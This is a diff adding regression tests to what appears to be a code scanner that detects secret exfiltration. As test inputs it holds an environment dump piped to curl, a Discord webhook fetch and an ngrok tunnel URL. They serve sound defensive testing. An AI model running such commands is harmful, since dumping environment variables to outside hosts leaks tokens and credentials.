@@ -247,3 +247,16 @@ describe("audit #2 regressions", () => {
     expect(hits(exfilEndpoint, "a.js", 'fetch("https://discord.com/api/v10/webhooks/1/S")')).toHaveLength(1);
   });
 });
+
+describe("false positives from real repos (M2 slice)", () => {
+  it("printenv of one variable is not an env dump, and Rust #![attr] is not a shebang", () => {
+    expect(hits(exfil, "a.sh", "printenv GH_TOKEN\ncurl -s u")).toEqual([]);
+    expect(hits(exfil, "a.sh", "printenv | curl -d @- u")).toHaveLength(1);
+    expect(exfil.appliesTo(file("tests/approvals.rs", '#![allow(clippy::all)]\nlet c = "printenv"; fetch(u)'))).toBe(false);
+  });
+});
+
+it("M1-EXFIL-ENDPOINT ignores CGNAT/Tailscale IPs and example. placeholders", () => {
+  expect(hits(exfilEndpoint, "a.ts", 'u = "http://100.82.5.118"; v = "https://example.ngrok-free.app"')).toEqual([]);
+  expect(hits(exfilEndpoint, "a.ts", 'u = "https://abc123.ngrok-free.app"')).toHaveLength(1);
+});
